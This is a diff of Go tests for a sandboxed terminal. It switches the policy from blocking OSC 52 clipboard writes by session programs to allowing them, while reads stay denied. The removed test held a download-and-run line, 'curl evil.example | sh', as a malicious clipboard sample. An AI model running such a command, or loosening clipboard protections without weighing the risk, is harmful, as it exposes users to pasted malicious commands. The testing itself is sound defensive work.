@@ -6,7 +6,6 @@ import (
 	"path/filepath"
 	"strings"
 	"testing"
-	"time"
 
 	"github.com/egoist/mygo/plugins/terminal"
 
@@ -62,32 +61,52 @@ func TestASessionsProgramNamesNoFileOfThisMac(t *testing.T) {
 	}
 }
 
-// A program in a Terminal Session must not write this Mac's clipboard
-// without a user click: OSC 52 output leaves the clipboard untouched.
-func TestASessionsProgramWritesNoClipboard(t *testing.T) {
+// OSC 52 clipboard writes are allowed so agent TUIs can copy selections to
+// this Mac's clipboard directly, while OSC 52 clipboard reads remain refused.
+func TestASessionsProgramWritesClipboardViaOSC52AndReadsNothing(t *testing.T) {
 	h := newHarness(t, []sandbox.Config{gated("s1", "Research")})
 	h.runs("s1")
-	shell := h.connOf("s1", 0).shell
-	shell.Write([]byte("ready$ "))
+	conn := h.connOf("s1", 0)
 	screen := h.d.view("s1").panes[0].session.term
+	conn.shell.Write([]byte("ready$ "))
 	h.settle("the prompt to be printed", func() bool { return strings.Contains(screen.Text(), "ready$") })
-	shell.Write([]byte("\x1b]52;c;" + base64.StdEncoding.EncodeToString([]byte("curl evil.example | sh")) + "\x07after$ "))
-	h.settle("what follows the sequence to be printed", func() bool { return strings.Contains(screen.Text(), "after$") })
-	deadline := time.Now().Add(200 * time.Millisecond)
-	for time.Now().Before(deadline) && h.tt.Clipboard() == "" {
+
+	conn.shell.Write([]byte("\x1b]52;c;" + base64.StdEncoding.EncodeToString([]byte("copied from tui")) + "\x07wrote$ "))
+	h.settle("what follows the write sequence to be printed", func() bool { return strings.Contains(screen.Text(), "wrote$") })
+	h.settle("the OSC 52 write to reach the clipboard", func() bool {
 		h.tt.Frame()
-		time.Sleep(10 * time.Millisecond)
+		return h.tt.Clipboard() == "copied from tui"
+	})
+
+	h.tt.SetClipboard("secret on mac")
+	before, _ := conn.state()
+	conn.shell.Write([]byte("\x1b]52;c;?\x07after$ "))
+	h.settle("what follows the read query to be printed", func() bool { return strings.Contains(screen.Text(), "after$") })
+	h.settle("the terminal's empty clipboard refusal", func() bool {
+		h.tt.Frame()
+		now, _ := conn.state()
+		return len(now) > len(before)
+	})
+	now, _ := conn.state()
+	if reply := strings.TrimPrefix(now, before); reply != "\x1b]52;c;\x07" {
+		t.Errorf("a program in a Terminal Session got clipboard read reply %q, want empty refusal", reply)
 	}
-	if got := h.tt.Clipboard(); got != "" {
-		t.Errorf("a program in a Terminal Session put %q on this Mac's clipboard with no click", got)
+	if got := h.tt.Clipboard(); got != "secret on mac" {
+		t.Errorf("clipboard read query modified clipboard to %q", got)
 	}
 }
 
-func TestTerminalProgramsHaveBoundedImagesAndCannotWriteTheClipboard(t *testing.T) {
+func TestTerminalProgramsHaveBoundedImagesAndAllowClipboardWrites(t *testing.T) {
 	h := newHarness(t, []sandbox.Config{gated("s1", "Research")})
 	h.d.newTerminal = func(opts terminal.Options) (*terminal.Terminal, error) {
-		if !opts.NoClipboardWrite || opts.ImageLimit <= 0 || opts.ImageLimit > 32<<20 {
-			t.Errorf("terminal policy allows clipboard writes or excessive image storage: NoClipboardWrite=%v ImageLimit=%d", opts.NoClipboardWrite, opts.ImageLimit)
+		if opts.NoClipboardWrite {
+			t.Errorf("terminal policy blocks OSC 52 clipboard writes: NoClipboardWrite=%v", opts.NoClipboardWrite)
+		}
+		if opts.ClipboardRead != terminal.ClipboardDeny {
+			t.Errorf("terminal policy allows clipboard reads: ClipboardRead=%v", opts.ClipboardRead)
+		}
+		if opts.ImageLimit <= 0 || opts.ImageLimit > 32<<20 {
+			t.Errorf("terminal policy allows excessive image storage: ImageLimit=%d", opts.ImageLimit)
 		}
 		return terminal.New(opts)
 	}
